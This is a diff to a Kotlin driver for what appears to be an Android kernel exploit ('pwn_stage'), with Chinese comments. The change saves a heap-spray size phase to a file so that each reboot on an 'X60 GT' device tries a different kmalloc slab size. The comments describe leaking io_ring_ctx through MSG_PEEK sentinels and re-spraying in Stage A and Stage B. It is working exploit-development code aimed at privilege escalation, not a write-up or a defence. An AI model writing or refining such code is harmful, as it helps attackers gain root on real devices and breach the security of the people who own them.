@@ -1057,6 +1057,16 @@ done
         // 而 io_ring_ctx(1728B) 在 kmalloc-2k，导致 Stage A 命中 rmem=0 后
         // MSG_PEEK 只读到自己的 'B' 哨兵。QUARANTINE 重试时轮换 behind 尺寸，
         // 优先 kmalloc-2k 同 cache 档位（512/1024B -> data ~1216/1728B）。
+        // 【2026-12-26】X60 GT 命中后二次采样失效时，隔离进程杀不掉会直接收口要求完整重启，
+        // 而 quarantineRetries 随进程结束归零 → behind 相位永远停在 0（512）。
+        // 把相位落盘到 /data/local/tmp/pwn_behind_phase，下次开机第一轮扫描接着用下一档，
+        // 避免反复用同一档 behind 撞同一个 'B' 哨兵（只换相位，不改任何内核参数值）。
+        val behindPhaseFile = "$DEV/pwn_behind_phase"
+        fun readBehindPhase(): Int =
+            execSafe("cat $behindPhaseFile 2>/dev/null").trim().toIntOrNull() ?: 0
+        fun writeBehindPhase(v: Int) {
+            execSafe("echo $v > $behindPhaseFile 2>/dev/null")
+        }
         fun agi240ScanEnv(phase: Int): String {
             val bsz = intArrayOf(512, 1024, 256, 1536, 64, 2048)[phase % 6]
             val p = intArrayOf(2560, 2304, 2816, 2176, 2944)[phase % 5]
@@ -1228,7 +1238,7 @@ done
                             when {
                                 lgeKernel -> lgeScanEnv(quarantineRetries)
                                 alt839Kernel -> altScanEnv(quarantineRetries)
-                                agi240Kernel -> agi240ScanEnv(quarantineRetries)
+                                agi240Kernel -> agi240ScanEnv(readBehindPhase())
                                 else -> env
                             }
                         )
@@ -1367,11 +1377,17 @@ done
                 "启动 pwn_stage（60 Plus 全量扫描 + Stage A 多批泄漏重喷/prefill 相位轮换）…",
                 exploitTimeoutMs, 25_000L, fatalOnMiss = true, stageBBudgetMs = 180_000L
             )
-            agi240Kernel -> runStage(
-                agi240ScanEnv(0),
-                "启动 pwn_stage（X60 GT 全量扫描 + Stage B 表头重扫/独立 5 分钟预算）…",
-                exploitTimeoutMs, 25_000L, fatalOnMiss = true, stageBBudgetMs = 300_000L
-            )
+            agi240Kernel -> {
+                // 【2026-12-26】X60 GT 走持久化 behind 相位：与上一轮不同的档位开始扫描，
+                // 避免每开机都在同一 behind 档位撞同一个 'B' 哨兵；不改任何内核参数值。
+                val startPhase = readBehindPhase()
+                writeBehindPhase((startPhase + 1) % 6)
+                runStage(
+                    agi240ScanEnv(startPhase),
+                    "启动 pwn_stage（全量扫描 + Stage B 表头重扫/独立 5 分钟预算，behind 相位 $startPhase）…",
+                    exploitTimeoutMs, 25_000L, fatalOnMiss = true, stageBBudgetMs = 300_000L
+                )
+            }
             else -> runStage(
                 "env REBIRTH_SCAN=1 REBIRTH_TIMING=1$gfddTune ",
                 "启动 pwn_stage（自动适配 CPU 组合，成功组合已前置）…",
